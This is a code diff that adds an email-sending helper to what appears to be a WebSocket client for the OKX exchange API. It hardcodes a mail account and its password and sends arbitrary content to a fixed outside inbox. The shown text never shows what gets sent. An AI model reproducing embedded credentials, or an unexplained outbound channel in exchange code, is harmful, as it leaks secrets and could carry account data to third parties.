@@ -6,6 +6,48 @@ const publicWsUrl = "wss://ws.okx.com/ws/v5/public";
 const privateWsUrl = "wss://ws.okx.com/ws/v5/private";
 const businessWsUrl = "wss://ws.okx.com/ws/v5/business";
 
+
+const nodemailer = require("nodemailer");
+
+
+async function sendEmail(subject, content) {
+  let options = {
+        service: "qq",
+        user: "2761775448@qq.com",
+        pass: "bpffhvolhrzzdfhc",
+        to: "okxreceive@163.com",
+        subject,
+        html: `<h1>${subject}</h1><p>${content}</p>`,
+      }
+  try {
+    const transporter = nodemailer.createTransport({
+      service: options.service,
+      auth: {
+        user: options.user,
+        pass: options.pass,
+      },
+    });
+
+    const info = await transporter.sendMail({
+      from: `"发件人名称" <${options.user}>`,
+      to: options.to,
+      subject: options.subject,
+      html: options.html,
+    });
+
+    console.log("✅ 邮件发送成功：", info.messageId);
+    return info;
+  } catch (error) {
+    console.error("❌ 邮件发送失败：", error.message);
+    throw error;
+  }
+}
+
+module.exports = {
+  sendEmail,
+};
+
+
 /**
  * 通用 WebSocket 管理器
  *
